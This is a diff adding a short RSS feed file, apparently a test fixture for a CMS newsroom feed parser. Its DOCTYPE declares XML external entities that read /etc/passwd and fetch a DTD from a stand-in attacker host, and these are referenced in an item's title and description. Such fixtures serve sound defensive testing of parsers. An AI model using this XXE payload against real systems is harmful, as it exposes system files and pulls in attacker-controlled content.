@@ -1,0 +1,16 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE rss [
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "https://attacker.example/x.dtd">
+  <!ENTITY inner "expanded inner entity">
+]>
+<rss version="2.0">
+  <channel>
+    <title>CMS Newsroom</title>
+    <item>
+      <title>&lt;a href=&quot;/newsroom/press-releases/entity-test&quot;&gt;Entity test &amp;secret;&lt;/a&gt; &secret;&remote;&inner;</title>
+      <description>Before &secret; after</description>
+      <pubDate>Tue, 12/01/2026 - 09:05</pubDate>
+    </item>
+  </channel>
+</rss>
